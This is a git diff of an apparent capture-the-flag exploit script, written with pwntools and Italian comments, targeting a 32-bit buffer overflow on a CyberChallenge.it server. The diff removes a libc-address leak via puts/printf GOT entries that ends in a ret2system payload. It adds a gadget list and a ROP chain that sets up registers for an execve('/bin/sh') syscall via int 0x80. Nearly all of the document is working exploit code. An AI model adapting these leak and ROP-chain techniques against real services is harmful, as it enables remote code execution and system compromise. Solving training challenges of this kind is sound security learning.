@@ -18,6 +18,8 @@ def start(argv=[], *a, **kw):
     '''Start the exploit against the target.'''
     if args.GDB:
         return gdb.debug([exe.path] + argv, gdbscript=gdbscript, *a, **kw)
+    if args.REMOTE:
+        return remote("rop.challs.cyberchallenge.it", 9130)
     else:
         return process([exe.path] + argv, *a, **kw)
 
@@ -38,24 +40,49 @@ continue
 # NX:         NX enabled
 # PIE:        No PIE (0x8048000)
 
+'''
+0x08048606 : pop eax ; int 0x80
+0x08048873 : pop ebp ; cld ; leave ; ret
+0x08048603 : pop ebp ; jmp 0x8048590
+0x080488f7 : pop ebp ; lea esp, [ecx - 4] ; ret
+0x0804872b : pop ebp ; ret
+0x080488f6 : pop ebx ; pop ebp ; lea esp, [ecx - 4] ; ret
+0x08048609 : pop ebx ; pop ecx ; ret
+0x08048958 : pop ebx ; pop esi ; pop edi ; pop ebp ; ret
+0x08048435 : pop ebx ; ret
+0x0804860c : pop edx ; ret
+0x0804860a : pop ecx ; ret
+0x08048609 : pop ebx ; pop ecx ; ret
+'''
+
+
 offset = 80
 
-main = 0x8048877
-
-popeax_int80 = 0x08048606
-popebx =0x08048435
 
 
-binsh = 0xf7f30140
+pop_eax_int80 = 0x08048606
+pop_ebx = 0x08048435
+pop_ebx_ecx = 0x08048609
+pop_ebx_esi_edi_ebp = 0x08048958
+pop_edx = 0x0804860c
+# pop_ecx = 0x0804860a      # Finisce per 0x0a --> '\n' quindi quando leggo quello dice "ah ok hai premuto invio mi fermo" DA NON USARE
 
-puts_PLT = exe.plt['puts']
-puts_GOT = exe.got['puts']
+# binshLibc = 0xf7f30140
 
-printf_PLT = exe.plt['printf']
-printf_GOT = exe.got['printf']
+binsh_insideBinary = 0x8049991
 
+
+payload = flat(
+    b"A"*offset,
+    pop_ebx_ecx, binsh_insideBinary, 0,
+    pop_edx, 0,
+    # pop_ecx, 0,
+    pop_eax_int80, 0x0b
+)
 
 # Provo a vedere se riesco a tornare al main
+
+# main = 0x8048877
 
 # Funziona
 # payload = flat(
@@ -70,80 +97,8 @@ printf_GOT = exe.got['printf']
 #     main
 # )
 
-payload_puts = flat(
-    b"A" * offset,
-    p32(printf_PLT),
-    p32(main),
-    p32(puts_GOT)
-)
+io = start()
 
-payload_printf = flat(
-    b"A" * offset,
-    p32(printf_PLT),
-    p32(main),
-    p32(printf_GOT)
-)
-
-
-# io = start()
-io = remote("rop.challs.cyberchallenge.it", 9130)
-
-print(io.recvuntil(b"Enter a number: "))
-
-print(io.sendline(payload_puts))
-
-print(io.recvuntil(b"Please enter a number!\n"))
-
-leak_puts_raw = io.recv(4)
-
-puts_leak = u32(leak_puts_raw)
-
-print("puts leak: " + hex(puts_leak))
-
-# ===========================================
-
-print(io.recvuntil(b"Enter a number: "))
-
-print(io.sendline(payload_printf))
-
-print(io.recvuntil(b"Please enter a number!\n"))
-
-leak_printf_raw = io.recv(4)
-
-printf_leak = u32(leak_printf_raw)
-
-print("printf leak: " + hex(printf_leak))
-
-printf_offset = 0x050b60
-libc_base = printf_leak - printf_offset
-
-print("libc base: " + hex(libc_base))
-
-
-binsh_offset = 0x17b8cf
-binsh = libc_base + binsh_offset
-
-print("binsh leak: " + hex(binsh))
-
-system_offset = 0x03cd10
-system_leak = libc_base + system_offset
-
-print("system: " + hex(system_leak))
-
-
-
-# payload = flat(
-#     b"A"*offset,
-#     popebx, binsh,
-#     popeax, 0x0b,
-# )
-
-payload = flat(
-    b"A" * offset,
-    system_leak,
-    0x0,
-    binsh
-)
 
 print(io.recvuntil(b"Enter a number: "))
 
